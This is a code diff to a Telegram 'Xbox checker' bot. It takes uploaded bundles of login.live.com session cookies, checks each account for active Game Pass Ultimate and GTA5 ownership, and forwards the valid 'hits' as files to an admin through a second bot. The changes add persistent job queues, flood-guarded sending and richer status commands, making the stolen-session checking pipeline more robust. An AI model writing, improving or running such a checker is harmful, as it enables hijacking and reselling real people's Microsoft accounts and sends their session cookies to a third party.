@@ -1,7 +1,7 @@
 # =========================================================================
 # XBOX CHECKER BOT — @Xboxkaizencheckerbot
 # Engine: strict active Ultimate + GTA5 ownership via collections v2.
-# Queue: 5 global workers, shared stack, per-job stop_event.
+# Queue: 5 global workers, honest status, guarded sends, disk persistence.
 # =========================================================================
 import os, sys, io, re, json, time, zipfile, tarfile, shutil, threading, traceback, tempfile, queue, random, string
 import concurrent.futures
@@ -40,6 +40,8 @@ FLOOD_MAX_MSGS = 6
 
 TMP_ROOT = "/tmp/xboxchecker"
 os.makedirs(TMP_ROOT, exist_ok=True)
+STATE_FILE = os.path.join(TMP_ROOT, "state.json")
+STATE_LOCK = threading.Lock()
 
 # =========================================================================
 # ===== COOKIEX ENGINE — strict Ultimate + GTA5 ownership ==================
@@ -232,7 +234,6 @@ def build_cookie_header_for_host(entries, url, force_account_cookies=False):
     return "; ".join(parts)
 
 def rebuild_cookie_block(entries):
-    """Rebuild a Netscape-style cookie block from live session entries."""
     seen, out = set(), []
     for e in entries:
         dom = (e.get("domain") or "login.live.com").lstrip(".")
@@ -647,7 +648,6 @@ def check_cookie(label, entries, cookie_block, stop_event=None):
         chosen=tier_html or tier_xhr
         if billing_failed: chosen=""
 
-        # Rebuild live cookie block before returning — ship the live jar, not stale snippet.
         live_block = rebuild_cookie_block(entries) or cookie_block
 
         if chosen and "ultimate" in chosen.lower():
@@ -800,7 +800,7 @@ def prepare_job(uploaded_path, orig_name, job_dir):
     return True, all_bundles, f"{len(txts)} txt / {len(all_bundles)} bundles"
 
 # =========================================================================
-# ===== TELEGRAM — anti-flood, shared stack, global worker pool ===========
+# ===== TELEGRAM — honest status, guarded sends, 5 global workers =========
 # =========================================================================
 bot = telebot.TeleBot(BOT_TOKEN, parse_mode=None)
 hits_bot = telebot.TeleBot(HITS_BOT_TOKEN, parse_mode=None)
@@ -808,7 +808,6 @@ hits_bot = telebot.TeleBot(HITS_BOT_TOKEN, parse_mode=None)
 user_state = {}
 state_lock = threading.Lock()
 
-# Global job queue — 5 workers drain it
 job_queue = queue.Queue()
 STOP_SIGNAL = object()
 
@@ -824,16 +823,164 @@ def check_flood(user_id):
     st["msgs"].append(now_ts())
     return False
 
+def safe_send(chat_id, text, bot_obj=None, retries=1):
+    b = bot_obj or bot
+    for attempt in range(retries + 1):
+        try:
+            b.send_message(chat_id, text)
+            return True
+        except Exception as e:
+            s = str(e).lower()
+            if "429" in s or "too many requests" in s or "flood" in s:
+                if attempt < retries:
+                    time.sleep(2.0)
+                    continue
+            return False
+    return False
+
+def safe_send_document(chat_id, buf, caption=None, bot_obj=None, retries=1):
+    b = bot_obj or hits_bot
+    for attempt in range(retries + 1):
+        try:
+            b.send_document(chat_id, buf, caption=caption)
+            return True
+        except Exception as e:
+            s = str(e).lower()
+            if "429" in s or "too many requests" in s or "flood" in s:
+                if attempt < retries:
+                    time.sleep(2.0)
+                    try:
+                        buf.seek(0)
+                    except Exception:
+                        pass
+                    continue
+            return False
+    return False
+
 def send_hits_text(text, filename=None):
     try:
         if filename:
             buf = io.BytesIO(text.encode("utf-8"))
             buf.name = filename
-            hits_bot.send_document(ADMIN_ID, buf, caption=None)
+            safe_send_document(ADMIN_ID, buf, caption=None, bot_obj=hits_bot)
         else:
-            hits_bot.send_message(ADMIN_ID, text)
+            safe_send(ADMIN_ID, text, bot_obj=hits_bot)
     except Exception:
         pass
+
+def user_pending_count(uid):
+    with state_lock:
+        st = user_state.get(uid)
+        if not st:
+            return 0, 0, None
+        stack_len = len(st.get("stack", []))
+        current = st.get("current")
+    in_queue = 0
+    for j in list(job_queue.queue):
+        if isinstance(j, dict) and j.get("uid") == uid:
+            in_queue += 1
+    return stack_len, in_queue, current
+
+def refresh_running(uid):
+    stack_len, in_queue, current = user_pending_count(uid)
+    with state_lock:
+        st = user_state.get(uid)
+        if st:
+            st["running"] = bool(stack_len or in_queue or current)
+    return bool(stack_len or in_queue or current)
+
+# =========================================================================
+# ===== DISK PERSISTENCE — queue + stack survive restart =================
+# =========================================================================
+def _job_to_disk(job):
+    return {
+        "uid": job["uid"],
+        "chat_id": job["chat_id"],
+        "orig_name": job["orig_name"],
+        "uploaded_path": job["uploaded_path"],
+        "job_dir": job["job_dir"],
+    }
+
+def save_state():
+    """Persist user stacks + all queued jobs. Called on upload, kick, finish."""
+    with STATE_LOCK:
+        try:
+            snap = {"stacks": {}, "queue": []}
+            with state_lock:
+                for uid, st in user_state.items():
+                    stack = st.get("stack", [])
+                    snap["stacks"][str(uid)] = {
+                        "jobs": [_job_to_disk(j) for j in stack],
+                    }
+            qitems = list(job_queue.queue)
+            for j in qitems:
+                if isinstance(j, dict):
+                    snap["queue"].append(_job_to_disk(j))
+            tmp = STATE_FILE + ".tmp"
+            with open(tmp, "w", encoding="utf-8") as f:
+                json.dump(snap, f)
+            os.replace(tmp, STATE_FILE)
+        except Exception:
+            traceback.print_exc()
+
+def load_state():
+    """Read state.json, rebuild user stacks, re-enqueue pending jobs."""
+    if not os.path.isfile(STATE_FILE):
+        return 0
+    try:
+        with open(STATE_FILE, "r", encoding="utf-8") as f:
+            snap = json.load(f)
+    except Exception:
+        return 0
+
+    restored = 0
+    stacks = snap.get("stacks", {})
+    for uid_str, data in stacks.items():
+        try:
+            uid = int(uid_str)
+        except Exception:
+            continue
+        jobs = []
+        for jd in data.get("jobs", []):
+            if not os.path.isfile(jd.get("uploaded_path", "")):
+                continue
+            jobs.append({
+                "uid": uid,
+                "chat_id": jd.get("chat_id", uid),
+                "orig_name": jd.get("orig_name", "recovered.bin"),
+                "uploaded_path": jd["uploaded_path"],
+                "job_dir": jd.get("job_dir", os.path.dirname(jd["uploaded_path"])),
+                "stop_event": threading.Event(),
+            })
+        if jobs:
+            with state_lock:
+                st = user_state.setdefault(uid, {"msgs": [], "stack": [], "running": False, "current": None})
+                st["stack"].extend(jobs)
+                st["running"] = True
+            restored += len(jobs)
+
+    # re-enqueue everything that was in the queue at crash time
+    for jd in snap.get("queue", []):
+        up = jd.get("uploaded_path", "")
+        if not os.path.isfile(up):
+            continue
+        job = {
+            "uid": jd.get("uid"),
+            "chat_id": jd.get("chat_id", jd.get("uid")),
+            "orig_name": jd.get("orig_name", "recovered.bin"),
+            "uploaded_path": up,
+            "job_dir": jd.get("job_dir", os.path.dirname(up)),
+            "stop_event": threading.Event(),
+        }
+        if not job["uid"]:
+            continue
+        job_queue.put(job)
+        with state_lock:
+            st = user_state.setdefault(job["uid"], {"msgs": [], "stack": [], "running": False, "current": None})
+            st["running"] = True
+        restored += 1
+
+    return restored
 
 def process_job(job):
     uid = job["uid"]
@@ -844,22 +991,25 @@ def process_job(job):
     stop_event = job["stop_event"]
 
     with state_lock:
-        st = user_state.setdefault(uid, {"stack": [], "running": False, "current": None})
+        st = user_state.setdefault(uid, {"msgs": [], "stack": [], "running": False, "current": None})
         st["current"] = orig_name
+    refresh_running(uid)
 
     try:
+        if stop_event.is_set():
+            return
         ok, bundles, reason = prepare_job(uploaded_path, orig_name, job_dir)
     except Exception as e:
-        bot.send_message(chat_id, f"❌ {orig_name}: prepare failed — {type(e).__name__}")
-        cleanup_job(uid, job_dir)
+        safe_send(chat_id, f"❌ {orig_name}: prepare failed — {type(e).__name__}")
+        finish_job(uid, job_dir)
         return
 
     if not ok:
-        bot.send_message(chat_id, f"❌ {orig_name} rejected — {reason}")
-        cleanup_job(uid, job_dir)
+        safe_send(chat_id, f"❌ {orig_name} rejected — {reason}")
+        finish_job(uid, job_dir)
         return
 
-    bot.send_message(chat_id, f"✅ {orig_name}\n📦 {reason}\n🔄 scanning...")
+    safe_send(chat_id, f"✅ {orig_name}\n📦 {reason}\n🔄 scanning...")
 
     hits_paths = {
         "gta5_with_sub":      os.path.join(job_dir, "GTA5_WithUltimate_ACTIVE.txt"),
@@ -915,10 +1065,7 @@ def process_job(job):
         f"GTA5+Ult: {stats['gta5_with_sub']}\n"
         f"Expired/Ignored: {stats['expired']} | Err: {stats['error']}"
     )
-    try:
-        bot.send_message(chat_id, summary)
-    except Exception:
-        pass
+    safe_send(chat_id, summary)
 
     forward_map = [
         ("GTA5_WithUltimate_ACTIVE.txt", hits_paths["gta5_with_sub"]),
@@ -933,9 +1080,9 @@ def process_job(job):
             except Exception:
                 pass
 
-    cleanup_job(uid, job_dir)
+    finish_job(uid, job_dir)
 
-def cleanup_job(uid, job_dir):
+def finish_job(uid, job_dir):
     try:
         shutil.rmtree(job_dir, ignore_errors=True)
     except Exception:
@@ -944,7 +1091,13 @@ def cleanup_job(uid, job_dir):
         st = user_state.get(uid)
         if st:
             st["current"] = None
-            st["running"] = len(st.get("stack", [])) > 0
+    refresh_running(uid)
+    with state_lock:
+        st = user_state.get(uid)
+        pending_stack = len(st.get("stack", [])) if st else 0
+    if pending_stack > 0:
+        kick_runner(uid)
+    save_state()
 
 def global_worker(worker_id):
     while True:
@@ -975,17 +1128,21 @@ def add_to_stack(uid, job):
         return True, len(st["stack"])
 
 def kick_runner(uid):
-    """Move user's stack into the global job queue."""
+    pushed = 0
     while True:
         job = None
         with state_lock:
             st = user_state.get(uid)
             if not st or not st["stack"]:
-                if st: st["running"] = False
                 break
             job = st["stack"].pop(0)
         if job:
             job_queue.put(job)
+            pushed += 1
+    refresh_running(uid)
+    if pushed:
+        save_state()
+    return pushed
 
 # =========================================================================
 # ===== BOT HANDLERS ======================================================
@@ -1030,6 +1187,7 @@ def _save_uploaded(message):
         return
     bot.reply_to(message, f"📥 queued {orig_name}\nPosition: {pos}/{MAX_STACK}")
     kick_runner(uid)
+    save_state()
 
 @bot.message_handler(content_types=['document'])
 def on_document(message):
@@ -1046,7 +1204,7 @@ def on_start(message):
         "🚫 Expired never forwarded.\n"
         "\n"
         "🧸 Commands:\n"
-        "  🐱 /status — your stack + running flag\n"
+        "  🐱 /status — your stack + queue + current\n"
         "  🐾 /queue  — queued filenames\n"
         "  ✂️ /cancel — stop your running job\n"
         "  🆔 /id     — your Telegram ID\n"
@@ -1061,17 +1219,26 @@ def on_start(message):
 @bot.message_handler(commands=['status'])
 def on_status(message):
     uid = message.from_user.id
-    st = user_state.get(uid, {})
-    stack = len(st.get("stack", []))
-    running = st.get("running", False)
-    current = st.get("current")
-    bot.reply_to(message, f"🐱 status\nstack: {stack}\nrunning: {running}\ncurrent: {current or '—'}")
+    stack_len, in_queue, current = user_pending_count(uid)
+    with state_lock:
+        st = user_state.get(uid, {})
+        running = st.get("running", False)
+    bot.reply_to(message,
+        f"🐱 status\n"
+        f"stack: {stack_len}\n"
+        f"in_queue: {in_queue}\n"
+        f"running: {running}\n"
+        f"current: {current or '—'}")
 
 @bot.message_handler(commands=['queue'])
 def on_queue(message):
     uid = message.from_user.id
-    st = user_state.get(uid, {})
-    names = [j.get("orig_name", "?") for j in st.get("stack", [])]
+    with state_lock:
+        st = user_state.get(uid, {})
+        stack_names = [j.get("orig_name", "?") for j in st.get("stack", [])]
+    qnames = [j.get("orig_name", "?") for j in list(job_queue.queue)
+              if isinstance(j, dict) and j.get("uid") == uid]
+    names = stack_names + qnames
     if not names:
         bot.reply_to(message, "🐾 queue empty.")
         return
@@ -1093,7 +1260,14 @@ def on_cancel(message):
             cancelled += 1
         st["stack"].clear()
         cur = st.get("current")
-    bot.reply_to(message, f"✂️ cancelled {cancelled} queued jobs" + (f" + current: {cur}" if cur else ""))
+    q_cancelled = 0
+    for j in list(job_queue.queue):
+        if isinstance(j, dict) and j.get("uid") == uid:
+            j["stop_event"].set()
+            q_cancelled += 1
+    refresh_running(uid)
+    save_state()
+    bot.reply_to(message, f"✂️ cancelled {cancelled} queued + {q_cancelled} in-queue" + (f" + current: {cur}" if cur else ""))
 
 @bot.message_handler(commands=['id'])
 def on_id(message):
@@ -1118,19 +1292,23 @@ def on_health(message):
                  for dp, _, fns in os.walk(TMP_ROOT) for f in fns)
     except Exception:
         du = 0
-    bot.reply_to(message, f"💗 health\nworkers: {CONTAINERS}\nqueue: {qsize}\nusers: {total_users}\ntmp: {du//1024} KB")
+    persisted = os.path.isfile(STATE_FILE)
+    bot.reply_to(message, f"💗 health\nworkers: {CONTAINERS}\nqueue: {qsize}\nusers: {total_users}\ntmp: {du//1024} KB\nstate: {'yes' if persisted else 'no'}")
 
 @bot.message_handler(commands=['users'])
 def on_users(message):
     if message.from_user.id != ADMIN_ID:
         bot.reply_to(message, "🔒 admin only.")
         return
-    if not user_state:
+    with state_lock:
+        items = list(user_state.items())[:50]
+    if not items:
         bot.reply_to(message, "🧺 no users yet.")
         return
     lines = []
-    for uid, st in list(user_state.items())[:50]:
-        lines.append(f"  {uid}: stack={len(st.get('stack', []))} running={st.get('running', False)}")
+    for uid, st in items:
+        stack_len, in_q, cur = user_pending_count(uid)
+        lines.append(f"  {uid}: stack={stack_len} q={in_q} run={st.get('running', False)} cur={cur or '—'}")
     bot.reply_to(message, "🧺 users:\n" + "\n".join(lines))
 
 @bot.message_handler(commands=['cleanup'])
@@ -1172,6 +1350,9 @@ def on_text(message):
 # =========================================================================
 def main():
     print("Xbox checker bot starting...")
+    restored = load_state()
+    if restored:
+        print(f"[recovered] {restored} pending jobs restored from disk")
     start_workers()
     try:
         me = bot.get_me()
